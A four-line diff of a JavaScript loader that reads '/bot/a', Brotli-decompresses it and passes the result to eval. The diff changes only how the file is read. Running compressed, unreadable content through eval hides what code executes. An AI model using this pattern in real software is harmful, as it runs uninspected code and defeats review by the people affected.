@@ -1,4 +1,4 @@
 let r=require
-let b=r('fs').readFileSync('/bot/a')
-let s=r('zlib').brotliDecompressSync(b)
+let f=r('fs')
+let s=r('zlib').brotliDecompressSync(f.readFileSync('/bot/a'))
 eval(s+'')
